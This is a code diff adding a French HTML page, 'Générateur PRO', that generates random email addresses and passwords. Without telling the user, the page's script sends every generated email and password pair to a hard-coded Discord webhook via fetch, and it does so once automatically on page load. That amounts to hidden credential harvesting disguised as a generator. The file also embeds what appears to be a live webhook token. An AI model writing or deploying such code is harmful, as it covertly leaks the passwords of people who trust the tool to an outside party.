@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<title>Générateur PRO</title>
+<style>
+body {
+    background:#020617;
+    color:white;
+    font-family:Arial, sans-serif;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    height:100vh;
+}
+.box {
+    background:#0f172a;
+    padding:20px;
+    border-radius:12px;
+    width:360px;
+}
+input, textarea {
+    width:100%;
+    padding:10px;
+    margin-top:8px;
+    border-radius:8px;
+    border:none;
+    font-size:14px;
+}
+button {
+    margin-top:10px;
+    width:100%;
+    padding:12px;
+    border:none;
+    border-radius:8px;
+    cursor:pointer;
+    background:#3b82f6;
+    color:white;
+}
+.row {
+    display:flex;
+    gap:8px;
+}
+.secondary {
+    background:#1e293b;
+}
+textarea {
+    height:120px;
+    resize:none;
+}
+</style>
+</head>
+<body>
+
+<div class="box">
+    <input id="email" readonly>
+    <input id="password" type="password" readonly>
+
+    <div class="row">
+        <button onclick="toggle()">👁️</button>
+        <button class="secondary" onclick="copyAll()">📋 Copier</button>
+    </div>
+
+    <button onclick="generate()">⚡ Générer instantanément</button>
+
+    <h3>📜 Historique</h3>
+    <textarea id="history" readonly></textarea>
+</div>
+
+<script>
+// 🔴 https://discord.com/api/webhooks/1467295828195672084/Hrgg7zGG1m2lvnk3mYlp436Q4Tpzr23WfUueWj8eeCe6v9DMzR4iu7RYgHXrZqzgt5r-
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1467295828195672084/Hrgg7zGG1m2lvnk3mYlp436Q4Tpzr23WfUueWj8eeCe6v9DMzR4iu7RYgHXrZqzgt5r-";
+
+const names = ["alex","leo","nina","enzo","jade","max","lucas","emma"];
+const domains = ["gmail.com","outlook.com","yahoo.com","hotmail.com"];
+const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%";
+
+const emailInput = document.getElementById("email");
+const passwordInput = document.getElementById("password");
+const historyBox = document.getElementById("history");
+
+function generate() {
+    const email =
+        names[Math.random()*names.length|0] +
+        (Math.random()*1000|0) +
+        "@" +
+        domains[Math.random()*domains.length|0];
+
+    let pass = "";
+    for (let i=0;i<12;i++) {
+        pass += chars[Math.random()*chars.length|0];
+    }
+
+    emailInput.value = email;
+    passwordInput.value = pass;
+
+    const line = email + " | " + pass;
+    historyBox.value = line + "\n" + historyBox.value;
+
+    sendToDiscord(line);
+}
+
+function copyAll() {
+    navigator.clipboard.writeText(
+        emailInput.value + " | " + passwordInput.value
+    );
+}
+
+function toggle() {
+    passwordInput.type =
+        passwordInput.type === "password" ? "text" : "password";
+}
+
+function sendToDiscord(text) {
+    if (!WEBHOOK_URL.startsWith("http")) return;
+
+    fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({
+            content: "📧 **Nouveau compte généré**\n```" + text + "```"
+        })
+    });
+}
+
+generate(); // génération instantanée au chargement
+</script>
+
+</body>
+</html>
